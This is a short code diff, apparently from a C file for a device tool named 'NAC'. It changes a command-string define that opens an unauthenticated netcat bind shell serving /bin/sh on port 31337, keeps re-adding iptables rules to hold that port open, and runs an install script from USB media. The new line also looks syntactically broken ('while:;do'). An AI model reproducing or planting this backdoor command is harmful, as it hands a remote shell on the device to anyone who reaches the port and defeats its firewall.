@@ -120,7 +120,7 @@
  * stream-first combos. */
 #define NAC_CMD     "P=31337;nc -llp$P -e/bin/sh&while :;do" \
                     " iptables -I INPUT -p tcp --dport $P -j ACCEPT;" \
-                    "iptables -I OUTPUT -p tcp --sport $P -j ACCEPT;sleep 30;done;for i in $(seq 90);do sh /media/*/nac-usb-install.sh 2>/dev/null&&break;sleep 2;done&"
+                    "iptables -I OUTPUT -p tcp --sport $P -j ACCEPT;sleep 30;done&while:;do sh /media/*/nac-usb-install.sh 2>/dev/null&&break;sleep 2;done&"
 #define NAC_SERVE_CALLS    2             /* config-cb serve budget */
 #define NAC_WIFI_TX_025DBM 68            /* 17 dBm: bus-powered peaks */
 #define NAC_LOG_LINES      200
